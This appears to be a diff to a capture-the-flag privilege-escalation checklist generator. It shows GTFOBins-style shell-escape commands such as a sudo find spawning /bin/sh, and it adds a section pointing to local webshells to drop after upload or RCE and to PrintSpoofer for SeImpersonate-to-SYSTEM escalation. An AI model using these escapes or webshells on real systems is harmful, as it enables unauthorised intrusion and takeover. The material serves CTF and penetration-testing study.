@@ -20,6 +20,9 @@ import re
 import sys
 from pathlib import Path
 
+sys.path.insert(0, str(Path(__file__).resolve().parent))
+import resources  # noqa: E402  (local webshells / privesc tools)
+
 # GTFOBins-style escapes (public, well-known). {} are the common CTF privesc binaries.
 GTFO: dict[str, dict[str, str]] = {
     "find":    {"sudo": r"sudo find . -exec /bin/sh \; -quit", "suid": r"find . -exec /bin/sh -p \; -quit"},
@@ -115,6 +118,17 @@ def checklist_md(os_: str = "linux") -> str:
         for c in cmds:
             out.append(f"    {c}")
         out.append("")
+    extras = []
+    ws = resources.webshells()
+    if ws:
+        extras.append(f"webshell to drop after upload/RCE: `{ws[0]}`")
+    if os_ == "windows" and resources.res("WindowsPrivilegeEscalation/PrintSpoofer"):
+        extras.append(f"SeImpersonate -> SYSTEM: PrintSpoofer in "
+                      f"`{resources.res('WindowsPrivilegeEscalation/PrintSpoofer')}`")
+    elif os_ != "windows" and resources.res("LinuxPrivilegeEscalation"):
+        extras.append(f"privesc references: `{resources.res('LinuxPrivilegeEscalation')}`")
+    if extras:
+        out += ["## Local arsenal", ""] + [f"- {e}" for e in extras] + [""]
     return "\n".join(out) + "\n"
 
 
